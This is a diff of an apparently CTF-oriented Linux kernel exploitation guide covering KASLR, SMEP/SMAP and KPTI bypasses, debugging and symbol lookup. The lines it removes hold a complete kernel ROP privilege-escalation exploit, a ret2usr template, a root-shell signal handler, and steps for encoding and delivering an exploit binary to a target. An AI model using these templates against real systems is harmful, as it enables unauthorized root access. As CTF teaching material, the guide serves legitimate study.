@@ -15,33 +15,12 @@
 - [GDB Kernel Module Debugging](#gdb-kernel-module-debugging)
 - [Initramfs and virtio-9p Workflow](#initramfs-and-virtio-9p-workflow)
 - [Finding Symbol Offsets Without CONFIG_KALLSYMS_ALL](#finding-symbol-offsets-without-config_kallsyms_all)
-- [Exploit Templates](#exploit-templates)
-  - [Full Kernel ROP Template (SMEP + KPTI)](#full-kernel-rop-template-smep--kpti)
-  - [ret2usr Template (No SMEP/SMAP)](#ret2usr-template-no-smepsmap)
-- [Exploit Delivery](#exploit-delivery)
 
 ---
 
 ## KASLR and FGKASLR Bypass
 
 ### KASLR Bypass via Stack Leak (hxp CTF 2020)
-
-Leak a kernel text pointer from the stack to compute the KASLR (Kernel Address Space Layout Randomization) slide:
-
-```c
-// Kernel base without KASLR
-#define KERNEL_BASE 0xffffffff81000000
-
-unsigned long leak[40];
-read(fd, leak, sizeof(leak));  // oversized read from vulnerable module
-
-// leak[38] contains a randomized kernel text pointer
-unsigned long kaslr_offset = (leak[38] & 0xffffffffffff0000) - KERNEL_BASE;
-
-// Apply offset to all addresses
-unsigned long commit_creds_kaslr = commit_creds + kaslr_offset;
-unsigned long pop_rdi_ret_kaslr = pop_rdi_ret + kaslr_offset;
-```
 
 **Other KASLR leak sources:**
 - `/proc/kallsyms` (if `kptr_restrict != 1`)
@@ -127,21 +106,6 @@ payload[off++] = user_ss;
 ### Method 2: Signal Handler (SIGSEGV)
 
 Register a SIGSEGV handler before the exploit. When `iretq` returns without KPTI handling, the page fault triggers SIGSEGV, which the handler catches to spawn a shell:
-
-```c
-#include <signal.h>
-
-void spawn_shell() {
-    if (getuid() == 0) system("/bin/sh");
-}
-
-// Before exploit:
-struct sigaction sa;
-sa.sa_handler = spawn_shell;
-sigemptyset(&sa.sa_mask);
-sa.sa_flags = 0;
-sigaction(SIGSEGV, &sa, NULL);
-```
 
 The ROP chain still calls `commit_creds(prepare_kernel_cred(0))` and does `swapgs; iretq` to userland. Even though the return faults due to wrong page table, the credentials are already committed. The SIGSEGV handler runs with root privileges.
 
@@ -241,15 +205,7 @@ fake_shstk = flat([pop_rdi_ret, 0, prepare_kernel_cred])
 
 ## SMEP / SMAP Bypass
 
-**SMEP (Supervisor Mode Execution Prevention):** Blocks executing userland pages from kernel mode.
-- **Bypass:** Use kernel ROP (kROP) chains — all gadgets from kernel `.text`. See [kernel.md - Kernel ROP](kernel.md#kernel-rop-with-prepare_kernel_cred--commit_creds).
-
-**SMAP (Supervisor Mode Access Prevention):** Blocks accessing userland memory from kernel mode.
-- **Bypass:** kROP with heap-resident chain (all data in kernel heap), or `stac`/`clac` gadgets to temporarily disable SMAP.
-
 **Direct CR4 modification (old kernels):** Write to CR4 to clear SMEP/SMAP bits. Blocked on modern kernels by `native_write_cr4()` pinning.
-
----
 
 ## KPTI / SMEP / SMAP Quick Reference
 
@@ -303,27 +259,11 @@ mkdir -p /home/ctf && mount -t 9p -o trans=virtio,version=9p2000.L hostshare /ho
 gcc exploit.c -static -o ./share/exploit
 ```
 
-**Extract and modify initramfs:**
-```bash
-# Extract
-mkdir initramfs && cd initramfs
-gzip -dc ../initramfs.cpio.gz | cpio -idmv
-
-# Modify /init for debugging (get root shell instead of unprivileged user)
-# Comment out: exec su -l ctf
-# Add: /bin/sh
-
-# Rebuild
-find . -print0 | cpio --null -ov --format=newc | gzip -9 > ../initramfs.cpio.gz
-```
-
 **Key modifications to `/init` for debugging:**
 - Comment out `exec su -l ctf` (or similar) to keep root privileges
 - Comment out `echo 1 > /proc/sys/kernel/kptr_restrict` to see `/proc/kallsyms`
 - Comment out `echo 1 > /proc/sys/kernel/dmesg_restrict` to see dmesg
 - Comment out `chmod 400 /proc/kallsyms` to read symbol addresses
-
----
 
 ## Finding Symbol Offsets Without CONFIG_KALLSYMS_ALL
 
@@ -353,150 +293,3 @@ hb *0xffffffff810c8c80
 # 2. Crash a process: gcc -static -o crash -xc - <<< 'int main(){((void(*)())0)();}'
 # 3. After override_creds returns, disassemble — look for data address in movzx
 ```
-
----
-
-## Exploit Templates
-
-### Full Kernel ROP Template (SMEP + KPTI)
-
-Complete exploit for kernel stack overflow with SMEP and KPTI enabled:
-
-```c
-#include <stdio.h>
-#include <stdlib.h>
-#include <fcntl.h>
-#include <unistd.h>
-#include <string.h>
-
-// Addresses from vmlinux (apply KASLR offset if needed)
-unsigned long prepare_kernel_cred;
-unsigned long commit_creds;
-unsigned long pop_rdi_ret;
-unsigned long mov_rdi_rax_pop1_ret;
-unsigned long kpti_trampoline;
-
-// Userland state
-unsigned long user_cs, user_ss, user_sp, user_rflags, user_rip;
-
-void save_userland_state() {
-    __asm__(".intel_syntax noprefix;"
-        "mov %[cs], cs;"
-        "mov %[ss], ss;"
-        "mov %[sp], rsp;"
-        "pushf; pop %[rflags];"
-        ".att_syntax;"
-        : [cs] "=r"(user_cs), [ss] "=r"(user_ss),
-          [sp] "=r"(user_sp), [rflags] "=r"(user_rflags));
-    user_rip = (unsigned long)spawn_shell;
-}
-
-void spawn_shell() {
-    if (getuid() == 0) {
-        printf("[+] root!\n");
-        system("/bin/sh");
-    } else {
-        printf("[-] privesc failed\n");
-        exit(1);
-    }
-}
-
-int main() {
-    save_userland_state();
-    int fd = open("/dev/hackme", O_RDWR);
-
-    // Step 1: Leak canary + KASLR base
-    unsigned long leak[40];
-    read(fd, leak, sizeof(leak));
-    unsigned long cookie = leak[16];
-    unsigned long kaslr_offset = (leak[38] & 0xffffffffffff0000) - 0xffffffff81000000;
-
-    // Step 2: Apply KASLR offset
-    prepare_kernel_cred += kaslr_offset;
-    commit_creds += kaslr_offset;
-    pop_rdi_ret += kaslr_offset;
-    mov_rdi_rax_pop1_ret += kaslr_offset;
-    kpti_trampoline += kaslr_offset;
-
-    // Step 3: Build ROP chain
-    unsigned long payload[50];
-    int off = 16;
-    payload[off++] = cookie;
-    payload[off++] = 0;  // rbx
-    payload[off++] = 0;  // r12
-    payload[off++] = 0;  // rbp
-
-    // prepare_kernel_cred(0) → commit_creds(result)
-    payload[off++] = pop_rdi_ret;
-    payload[off++] = 0;
-    payload[off++] = prepare_kernel_cred;
-    payload[off++] = mov_rdi_rax_pop1_ret;
-    payload[off++] = 0;  // pop rbx padding
-    payload[off++] = commit_creds;
-
-    // KPTI-safe return to userland
-    payload[off++] = kpti_trampoline + 22;
-    payload[off++] = 0;  // padding
-    payload[off++] = 0;  // padding
-    payload[off++] = user_rip;
-    payload[off++] = user_cs;
-    payload[off++] = user_rflags;
-    payload[off++] = user_sp;
-    payload[off++] = user_ss;
-
-    write(fd, payload, sizeof(payload));
-    return 0;
-}
-```
-
-### ret2usr Template (No SMEP/SMAP)
-
-```c
-void privesc() {
-    __asm__(".intel_syntax noprefix;"
-        "movabs rax, %[prepare_kernel_cred];"
-        "xor rdi, rdi;"
-        "call rax;"
-        "mov rdi, rax;"
-        "movabs rax, %[commit_creds];"
-        "call rax;"
-        "swapgs;"
-        "mov r15, %[user_ss];   push r15;"
-        "mov r15, %[user_sp];   push r15;"
-        "mov r15, %[user_rflags]; push r15;"
-        "mov r15, %[user_cs];   push r15;"
-        "mov r15, %[user_rip];  push r15;"
-        "iretq;"
-        ".att_syntax;"
-        : : [prepare_kernel_cred] "r"(prepare_kernel_cred),
-            [commit_creds] "r"(commit_creds),
-            [user_ss] "r"(user_ss), [user_sp] "r"(user_sp),
-            [user_rflags] "r"(user_rflags),
-            [user_cs] "r"(user_cs), [user_rip] "r"(user_rip));
-}
-```
-
----
-
-## Exploit Delivery
-
-Kernel exploits are typically large static binaries. Minimize size for remote delivery:
-
-```bash
-# 1. Compile with musl-libc (much smaller than glibc)
-musl-gcc -static -O2 -o exploit exploit.c
-
-# 2. Strip symbols
-strip exploit
-
-# 3. Compress and encode for transfer
-gzip exploit && base64 exploit.gz > exploit.b64
-
-# 4. On target: decode and decompress
-base64 -d exploit.b64 | gunzip > /tmp/exploit && chmod +x /tmp/exploit
-
-# Optional: UPX compression (further reduces size)
-upx --best exploit
-```
-
-**Common pitfall:** If the exploit uses `setxattr()` with a file path, ensure the file exists in the remote environment. Local path (`/tmp/exploit`) may differ from remote path (`/home/user/exploit`).
